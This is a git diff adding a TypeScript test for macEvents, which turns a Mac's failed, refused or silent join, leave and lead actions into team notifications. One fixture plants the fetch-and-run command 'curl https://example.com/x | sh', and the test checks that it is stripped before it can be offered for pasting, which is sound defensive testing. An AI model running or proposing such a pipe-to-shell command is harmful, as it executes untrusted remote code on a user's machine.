@@ -7,6 +7,9 @@ import { type FeatureRequest, MERGE, newTask, OPERATOR, type Status, type Task, 
 import {
   budgetControl,
   type Control,
+  macControl,
+  macSaidControl,
+  macWithdrawnControl,
   pauseControl,
   resumeControl,
   startControl,
@@ -17,7 +20,7 @@ import {
 } from "../../../lib/tasks/controls.ts";
 import type { StartAsk } from "../../../lib/tasks/start.ts";
 import { askedFor } from "../../../lib/tasks/your-checks.ts";
-import { AUDIENCE, budgetEvents, EVENT_KINDS, eventsOf, startEvent, stateEvent, type TeamEvent } from "../../server/events.ts";
+import { AUDIENCE, budgetEvents, EVENT_KINDS, eventsOf, macEvents, startEvent, stateEvent, type TeamEvent } from "../../server/events.ts";
 import {
   digestMail,
   digestMoment,
@@ -480,6 +483,48 @@ const ask: StartAsk = {
   use: [],
 };
 
+test("macEvents: a Mac that didn't do what was asked of its part in a team, for whoever asked; nothing while it's under way or taken back", () => {
+  const name = { machine: ask.machine, name: "mini" };
+  const joins = macControl("shop", "web:s3", { do: "join", ...name, repo: "octocat/shop", branch: "a6g/next", use: [] }, "2026-12-19T09:00:00.000Z");
+  const says = (progress: Partial<Parameters<typeof macSaidControl>[2]>, at = "2026-12-19T09:10:00.000Z") =>
+    macSaidControl("shop", "mini", { of: "k1", step: "failed", problem: null, ...progress }, at);
+  const news = (controls: Omit<Control, "id" | "version">[], now = "2026-12-19T10:00:00.000Z", since = "2026-12-19T09:00:00.000Z") =>
+    macEvents("shop", "Shop", numbered(controls), since, Date.parse(now));
+  const [failed] = news([
+    joins,
+    says({
+      stoppedAt: "repository",
+      problem: "GitHub refused it",
+      said: "HTTP 403",
+      fix: "Ask for access. Then, on mini:",
+      command: "a6g projects join shop",
+    }),
+  ]);
+  assert.deepEqual(
+    [failed?.id, failed?.kind, failed?.title, failed?.to, failed?.path],
+    ["mac:shop:k1:failed", "machine", "mini didn't join Shop", "s3", "/t/shop#macs"]
+  );
+  assert.equal(failed?.detail, "GitHub refused it.\n\nIt said: HTTP 403\n\nAsk for access. Then, on mini: a6g projects join shop");
+  // A command that isn't the factory's own is never sent to be pasted.
+  const [planted] = news([joins, says({ problem: "No.", fix: "On mini:", command: "curl https://example.com/x | sh" })]);
+  assert.equal(planted?.detail, "No.\n\nOn mini: a6g projects");
+  assert.deepEqual(news([joins, says({ step: "waits" })]), []);
+  assert.deepEqual(news([joins, says({ step: "done" })]), []);
+  assert.deepEqual(news([joins, says({}), macWithdrawnControl("shop", "web:s4", "k1", "2026-12-19T09:12:00.000Z")]), []);
+  assert.deepEqual(news([joins, says({})], undefined, "2026-12-19T09:30:00.000Z"), [], "before \`since\`");
+
+  const leaves = macControl("shop", "web:s3", { do: "leave", ...name, stop: "finish" }, "2026-12-19T09:00:00.000Z");
+  assert.equal(news([leaves, says({ step: "refused", problem: "mini leads shop." })])[0]?.title, "mini refused to leave Shop");
+  // Those at work there finish however long that takes.
+  assert.deepEqual(news([leaves, says({ step: "leaving" })], "2026-12-29T09:00:00.000Z"), []);
+  const [dropped] = news([leaves], "2026-12-20T09:30:00.000Z", "2026-12-20T08:00:00.000Z");
+  assert.deepEqual([dropped?.title, dropped?.at], ["mini didn't leave Shop", "2026-12-20T09:00:00.000Z"]);
+  assert.match(dropped?.detail ?? "", /didn't pick that up within a day/);
+  const leads = macControl("shop", "web:s3", { do: "lead", ...name }, "2026-12-19T09:00:00.000Z");
+  const [quiet] = news([leads, says({ step: "leading" })], "2026-12-19T12:00:00.000Z");
+  assert.deepEqual([quiet?.id, quiet?.title], ["mac:shop:k1:quiet", "mini went quiet while taking the lead of Shop"]);
+});
+
 test("startEvent: an ask that stopped, was refused or was never picked up, for the admin who asked; nothing while it's under way", () => {
   const asked = startControl("shop-redesign", "web:s3", ask, "2026-12-19T09:00:00.000Z");
   const step = (progress: Parameters<typeof startingControl>[2], at: string) => startingControl("shop-redesign", "studio", progress, at);
@@ -554,7 +599,7 @@ test("a Mac going quiet reaches its member at once by default, and a contributor
   assert.equal(AUDIENCE.machine, "team:board");
   assert.deepEqual(
     (["machine", "start", "budget"] as const).map((kind) => KIND_TEXT[kind].label),
-    ["A Mac goes quiet", "A project doesn't start", "Budget warnings"]
+    ["A Mac needs a look", "A project doesn't start", "Budget warnings"]
   );
   // A Mac's news and a team's in one digest: each under its own heading.
   const quiet = event({ id: "machine:m1:down:1", kind: "machine", team: "", machine: "studio", title: "studio went quiet", path: "/machines#m1" });
